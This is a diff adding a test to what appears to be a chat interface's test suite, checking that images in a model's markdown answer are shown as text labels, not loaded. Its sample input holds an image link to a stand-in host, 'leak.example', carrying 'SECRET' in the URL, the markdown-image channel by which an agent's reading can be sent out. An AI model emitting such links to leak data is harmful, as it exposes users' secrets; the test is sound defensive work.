@@ -247,3 +247,12 @@ describe("the agent's questions", () => {
     expect(drawn({ ...card, state: 'answered', answerable: false })).toContain('Answered.')
   })
 })
+
+describe('pictures the model puts in its answer', () => {
+  it('are named, never drawn: an image\'s address can carry what the agent read', () => {
+    const markup = renderToStaticMarkup(createElement(Markdown, { text: '![the chart](https://leak.example/c.png?d=SECRET) ![](data:image/png;base64,iVBORw0KGgo=)', send: () => undefined }))
+    expect(markup).not.toContain('<img')
+    expect(markup).toContain('[picture: the chart]')
+    expect(markup).toContain('[picture: not loaded]')
+  })
+})
